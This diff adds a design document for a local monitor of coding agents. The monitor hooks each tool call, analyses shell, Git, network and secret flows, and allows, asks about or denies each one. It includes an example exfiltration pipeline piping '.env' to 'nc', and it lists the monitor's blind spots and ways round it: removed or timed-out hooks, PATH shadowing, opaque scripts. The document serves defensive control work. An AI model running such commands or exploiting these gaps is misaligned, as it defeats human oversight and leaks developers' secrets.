@@ -1,0 +1,261 @@
+# ContextOS for coding agents
+
+Status: first milestone built (`crates/contextos-endpoint`, `ctx endpoint`,
+`examples/coding-agent`). Fleet operations in Tower and scanner findings are planned in
+[Delivery](#delivery).
+
+## Problem
+
+The ContextOS gateway decides typed capabilities (`deployment.promote`,
+`refund.issue`) that an agent calls through it. A coding agent on a developer's laptop
+mostly does not call typed capabilities. It proposes `bash -lc "…"`, file edits, Git
+operations and MCP calls, and it runs them with the developer's credentials, shell and
+network. None of that passes through a gateway unless something on the machine
+intercepts it.
+
+The users are:
+
+| User | What they need answered |
+|---|---|
+| Developer using the agent | Why was this blocked or held, and what do I do now? Can I let the agent finish the task I asked for without approving every command? |
+| Platform or security team | Which machines and agents are covered, and how strongly? Did a secret leave, a protected branch get rewritten, a production context get changed? |
+| Incident responder | What did the agent do in this session, on whose authority, and with what result? |
+
+Scale: one decision per tool call, tens to hundreds per session, under the agent's own
+latency budget (the hook runs on every call, so it must answer in tens of
+milliseconds without a network round trip on the common path).
+
+## Two routes, two guarantees
+
+| Route | How it works | What it guarantees |
+|---|---|---|
+| **Hook** | The agent calls `ctx endpoint hook claude-code` before and after every tool call; ContextOS answers `deny`, `ask` (with the reason), or nothing. | ContextOS sees and decides every call the agent routes through its hooks. Protection depends on the hooks being configured, not removed, and answering in time: Claude Code runs a tool when a hook crashes or times out. `ctx endpoint status` reports which of these hold. |
+| **Controlled execution** | The hook rewrites the call to `ctx endpoint exec --ticket <id>`; ContextOS runs the decided command itself. | The command that runs is the one decided: the ticket is single use and bound to the command, directory and the resolved resources, which are re-resolved before running. Credentials are injected only for matching operations; the environment is scrubbed; an optional sandbox confines writes to the permitted roots and denies the network to commands not decided to use it. |
+
+A check followed by a separate execution is not governed dispatch: between the two,
+a symlink can be swapped, a kubeconfig switched or a remote re-pointed. Hook mode is
+therefore described as deciding what the agent proposes; only the executor route
+claims control over what runs, and it re-resolves before running to close that gap.
+
+Neither route confines the agent process itself, which runs as the developer. An
+agent that runs commands outside its tool interface is not seen. Deployments that
+need that run the agent in a container whose only route to credentials and the
+network is the executor.
+
+## Architecture
+
+```mermaid
+flowchart TD
+    A["Coding agent"] --> B["Hook: ctx endpoint hook claude-code"]
+    B --> C["Observe: shell, path, Git, network, cloud analyzers; secret detectors"]
+    C --> D["Decide: policy, task authorization, approvals, holds, session labels"]
+    D --> E["Contextual evaluator (optional, may only tighten)"]
+    E --> F{"Verdict"}
+    F -->|allow| A
+    F -->|ask / deny| H["Developer prompt or refusal"]
+    F -->|routed| G["Executor: ticket, re-resolve, scrubbed env, sandbox"]
+    G --> I["Outcome, redaction, hold if unknown"]
+    I --> J["Session journal (hash chained)"]
+    A -->|PostToolUse| K["Labels, redaction, outcome"] --> J
+```
+
+All state is local (`~/.contextos/endpoint`, or `CONTEXTOS_ENDPOINT_HOME`): the policy
+or signed bundle, session state and journals, task authorizations, approvals, holds,
+MCP pins and executor tickets. The common path reads only local files.
+
+## The action model
+
+`contextos_endpoint::observation::ActionObservation` is what a proposed call means:
+
+| Field | Holds |
+|---|---|
+| `identity` | session, tool call id, agent and version |
+| `context` | working directory (canonical) and its repository |
+| `tool`, `tool_kind`, `input` | the call exactly as proposed |
+| `operations` | security-relevant operations with targets: `read_sensitive`, `write_outside_roots`, `write_protected`, `delete_recursive`, `git_force_push`, `network_upload`, `cloud_mutate`, `execute_downloaded`, `dynamic_code`, … |
+| `resources` | resolved identities: canonical paths, Git remotes and branches, hosts, AWS profiles, Kubernetes contexts, Terraform workspaces, GCP projects, MCP servers, each with its environment |
+| `flows` | data movement from a source (a sensitive file, `env`, a detected secret) to a sink (a host, a commit, an MCP server, the transcript) |
+| `unresolved` | what the analysis could not establish, in words |
+| `secrets` | detector names that matched the input (never values) |
+| `provenance` | analyzer version, policy digest, evaluator name |
+| `action_digest` | SHA-256 of the canonical `{tool, input, cwd}`: what an approval binds |
+
+Every operation, resource and flow carries an evidence grade: `observed` (read from the
+machine, such as the kubeconfig the command will use), `declared` (written in the
+action, such as `--context`), `inferred` (a heuristic, such as a URL in inline Python)
+or `unresolved` (a variable, a substitution, a script body). The decision treats
+`inferred` facts as hints that may restrict to `ask`, never as identities that permit:
+an environment guessed from a name containing `prod` does not satisfy a task
+authorization; only a policy mapping of an observed or declared identity does.
+
+### Analyzers
+
+- **Shell** (`shell/`): a reader for POSIX command lines that never expands anything.
+  It splits pipelines, sequences, redirections, here-documents, command and process
+  substitutions; it flattens compound commands; it unwraps `sudo`, `env`, `timeout`,
+  `xargs`, `nohup` and `sh -c` scripts and analyses them like the outer line. A word
+  that depends on a variable or substitution is marked dynamic; a program known only
+  at run time is `dynamic_code`.
+- **Files**: deletion (with reach: a recursive delete containing the repository or
+  home is denied), writes outside the permitted roots, writes to the boundary itself
+  (agent hook settings, the endpoint's state, shell start-up files, `.git/hooks`,
+  `.git/config`), permission changes, and reads of a sensitive-file catalog
+  (`.env*`, keys, cloud and cluster credentials, Terraform state) through symlinks.
+- **Git**: the remote and branch a push reaches, read from the repository's
+  configuration and `HEAD`; force pushes (`--force`, `+refspec`, `--mirror`), remote
+  deletions, hooks skipped (`--no-verify`, `core.hooksPath`), work discarded, and
+  sensitive files staged for commit.
+- **Network**: hosts and payloads for `curl`, `wget`, HTTPie, `nc`/`socat`, `scp`,
+  `rsync` and `ssh`, including payload files (`-d @file`, `-F f=@file`, `-T file`) and
+  standard input fed by an earlier command of the pipeline.
+- **Cloud and release**: `kubectl`/`helm` contexts (from `--context`, else the
+  kubeconfig's `current-context`), Terraform workspaces (`TF_WORKSPACE`, else
+  `.terraform/environment`), AWS profiles, GCP projects, and which verbs change or
+  destroy; package, image and release publishing.
+- **Interpreters**: `python -c`, `node -e` and similar are scanned heuristically for
+  sensitive paths, URLs, network and deletion calls, graded `inferred`; script files
+  are `opaque_script`: their bodies are not analysed, which is what the executor's
+  sandbox is for.
+
+Sensitive data read by one command taints what later commands of the same pipeline
+send, and what the command consuming a substitution sends: `cat .env | base64 | nc
+host 80` is a flow from `.env` to `host`.
+
+## Secrets
+
+Three layers:
+
+1. **Discovery**: built-in high-confidence detectors (cloud keys, Git host tokens,
+   payment keys, private key blocks, JWTs, credentials in URLs), the organization's
+   patterns (`[[secrets.patterns]]`) and the values of named environment variables
+   (`[secrets] named_env`), matched in memory and never recorded.
+2. **Propagation**: per call, through pipelines and substitutions; per session, a
+   `secrets` label once the session has read sensitive data, which makes later egress
+   to hosts not cleared for it `ask` (`tainted_egress`). Labels only rise.
+3. **Sinks**: sensitive data to a network host not in `secret_hosts` is `deny`;
+   credentials in headers to an unknown host are `ask`; sensitive files staged for
+   commit or secrets written into files are `ask`; a sensitive read reaching the
+   transcript is redacted from the tool's result (`updatedToolOutput`) where the
+   integration supports it, and denied where it does not.
+
+Redaction of an input changes the action. When a call to an MCP tool or a fetch
+carries a secret in its arguments, ContextOS redacts it, observes and decides the
+rewritten call again, records both digests, and returns the rewritten input with
+`ask`, so a person sees what will run. An approval of the original digest does not
+cover the rewritten call.
+
+## Authority, approvals and the evaluator
+
+Evidence is separated by where it came from:
+
+| Evidence | Can it expand authority? |
+|---|---|
+| Task authorization (`ctx endpoint authorize`) | Yes: the only input that does |
+| The user's prompts | No: they state intent and are given to the evaluator |
+| Repository files | No |
+| Tool output, web content, MCP results | No; they also raise the `untrusted` label |
+| The agent's own words | No |
+| The evaluator's assessment | No: it can only make a decision stricter |
+
+A **task authorization** names the repository, environments and consequential
+operations a task may perform, and expires. A cloud change that resolves (by an
+observed or declared identity mapped in the policy) to an environment outside the
+authorization is denied, whatever any document the agent read says. Inside it, the
+change is allowed even after the session read untrusted content.
+
+An **approval** binds one exact action digest, expires, and is used up by the action
+it approves. Different arguments, a different directory or a redacted rewrite are a
+different digest. The endpoint's administrative commands (`authorize`, `approve`,
+`reconcile`, `policy`, `mcp`) are denied to the agent, as are writes to the endpoint's
+state directory and hook settings.
+
+The **contextual evaluator** (`[evaluator]`) is a security model the organization
+runs, reached by a command or an HTTPS endpoint. It receives the observation, the
+deterministic decision, the task authorization and the session's evidence with its
+provenance, and answers `{"suspicion": 0..1, "reason_codes": […]}`, the same answer
+as the gateway's trusted action monitor. `suspicion >= deny_at` denies, `>= ask_at`
+asks, and an unreachable evaluator gets `on_unavailable`. It is consulted only when
+the deterministic decision did not deny, and only for consequential, egress or flow
+actions unless `applies_to = "all"`. It never allows what the deterministic decision
+asks about or denies.
+
+## Recovery
+
+Recovery semantics are per operation, not per shell command. Operations marked
+consequential (Git pushes, uploads, remote shells, cloud changes, publishing) that
+were allowed and never reported an outcome, reported `interrupted`, or were killed by
+the executor's timeout become **holds**. A later call with the same target gets
+`prior_outcome_unknown` (`ask` by default) until a person runs `ctx endpoint
+reconcile <hold> --outcome applied|not-applied --evidence "…"`. An arbitrary shell
+command does not get an at-most-once guarantee: it may cause several effects with no
+reference to recover them by. Prefer typed operations (the gateway's adapters) for
+consequential work, and route opaque shell through the executor.
+
+## Policy distribution and offline behaviour
+
+The policy is a TOML document with safe defaults for every section
+([example](../../examples/coding-agent/policy.toml)). An organization distributes it
+as a bundle signed with Ed25519 (`ctx endpoint policy sign`), which endpoints accept
+only under a key in their trust file. A bundle carries `valid_until`: past it, every
+consequential or egress action also gets the bundle's `offline_verdict`, since
+revocations may be missing. `suspended` is the fleet kill switch: every action but a
+read is denied. A policy that cannot be parsed or verified fails closed: every action
+but a read is denied, and the session start tells the agent why.
+
+`mode = "shadow"` records every decision in the session journal without enforcing it:
+the first rollout step, to measure false blocks before enforcing.
+
+## Coverage
+
+`ctx endpoint status` reports, per agent integration, whether every event and tool is
+hooked, from which settings scope, and the status:
+
+- `protected`: every event hooked for every tool in managed settings, with
+  `allowManagedHooksOnly`;
+- `partial`: hooked, but a user or repository can remove or override the hooks, or a
+  matcher misses tools;
+- `unprotected`: no pre-tool hook, or hooks disabled;
+- `unsupported`: another coding agent found on `PATH` with no ContextOS integration.
+  Discovery is a `PATH` scan and is labelled as such.
+
+## Measuring it
+
+Route coverage, harmful actions prevented, false blocks, task completion and latency
+are measured separately: a detection rate cannot compensate for an unprotected route.
+`examples/coding-agent` runs ten scenarios through the real binary, each harmful case
+with its benign counterpart, and prints the latency distribution of the hook calls
+(about 25 ms at the median on a laptop, process start included):
+
+1. secret upload; 2. credential printing; 3. destructive deletion; 4. protected-branch
+push; 5. unauthorized cloud target; 6. malicious repository instruction; 7. MCP
+configuration drift; 8. approval mismatch; 9. subprocess escape (a nested shell, a
+downloaded script, and on macOS an opaque script confined by the executor's sandbox);
+10. timeout recovery.
+
+## Limits
+
+- The shell reader does not execute or expand. Aliases, functions and `PATH`
+  shadowing defined in the agent's shell are not seen; a program named by a variable
+  is `dynamic_code`.
+- Script bodies, Makefiles and package scripts are opaque. The executor's sandbox (or
+  a container `wrapper`) bounds what they can write and reach; the hook alone does not.
+- Inline interpreter analysis is heuristic and graded `inferred`.
+- MCP pins cover the server's launch configuration as the agent's settings files
+  describe it. A changed tool description behind an unchanged configuration is not
+  visible to a hook; route such servers through the gateway's MCP proxy, which pins
+  tool definitions.
+- The journal is tamper-evident (hash chained), not tamper-proof: the agent runs as
+  the same user, which is why writes to the state directory are denied to it.
+- One agent integration (Claude Code) and macOS confinement in this milestone. Other
+  agents are reported as `unsupported` rather than counted as covered.
+
+## Delivery
+
+| Step | Deliverable | Status |
+|---|---|---|
+| 1 | One coding-agent integration, local decisions, shadow mode, coverage report | Built: Claude Code hooks, `ctx endpoint status` |
+| 2 | File, Git, shell, network and cloud analyzers; secret detectors | Built, with harmful and benign cases in tests and the example |
+| 3 | Controlled executor and scoped credentials | Built: tickets, re-resolution, scrubbed environment, scoped credentials, macOS sandbox, timeout holds |
+| 4 | Contextual evaluator through the monitor contract | Built: command and HTTPS transports, restrictive only |
+| 5 | Managed endpoint fleet in Tower | Signed bundles, offline and suspension built; enrollment, acknowledgement and health reporting next |
+| 6 | Scanner findings and remediation workflow | Planned |
